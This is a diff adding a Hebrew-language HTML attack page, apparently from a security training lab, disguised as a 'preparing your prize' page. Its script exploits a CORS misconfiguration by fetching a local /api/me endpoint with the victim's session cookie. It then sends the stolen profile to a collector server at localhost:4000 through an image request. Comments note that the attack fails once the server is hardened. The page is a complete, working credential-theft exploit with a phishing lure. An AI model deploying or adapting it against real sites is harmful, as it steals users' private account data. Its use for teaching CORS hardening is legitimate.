@@ -1,0 +1,45 @@
+<!DOCTYPE html>
+<html lang="he" dir="rtl">
+<head>
+  <meta charset="UTF-8">
+  <title>טוען את הפרס שלך...</title>
+  <style>
+    body { font-family: system-ui, sans-serif; max-width: 720px; margin: 40px auto; padding: 0 20px; }
+    pre { background: #111; color: #0f0; padding: 12px; border-radius: 8px; direction: ltr; white-space: pre-wrap; }
+  </style>
+</head>
+<body>
+  <h1>🎁 מכינים את הפרס...</h1>
+  <p>סטטוס: <span id="status">מנסה לקרוא את הפרופיל הפרטי...</span></p>
+  <pre id="out"></pre>
+
+  <script>
+    // חולשה 3 - CORS Misconfiguration:
+    // הדפדפן שולח את עוגיית הסשן של הקורבן (credentials:'include').
+    // אם השרת מחזיר Access-Control-Allow-Origin שמשקף את מקור התוקף
+    // יחד עם Allow-Credentials, ה-JS של התוקף יכול לקרוא את התשובה הפרטית.
+    (async () => {
+      const status = document.getElementById("status");
+      const out = document.getElementById("out");
+      try {
+        const res = await fetch("http://localhost:3000/api/me", { credentials: "include" });
+        const data = await res.json();
+        out.textContent = JSON.stringify(data, null, 2);
+
+        if (data.user) {
+          status.textContent = "✅ המידע הפרטי נגנב ונשלח לשרת התוקף!";
+          // שליחת המידע הגנוב לשרת התוקף.
+          new Image().src = "http://localhost:4000/collect?label=cors-profile&data="
+            + encodeURIComponent(JSON.stringify(data.user));
+        } else {
+          status.textContent = "ℹ️ התקבלה תשובה, אבל אין משתמשת מחוברת (התחברי קודם באתר).";
+        }
+      } catch (err) {
+        // בשלב ההקשחה הדפדפן חוסם את הקריאה ונזרקת שגיאה כאן.
+        status.textContent = "❌ הדפדפן חסם את קריאת התשובה (CORS). התקיפה נכשלה.";
+        out.textContent = String(err);
+      }
+    })();
+  </script>
+</body>
+</html>
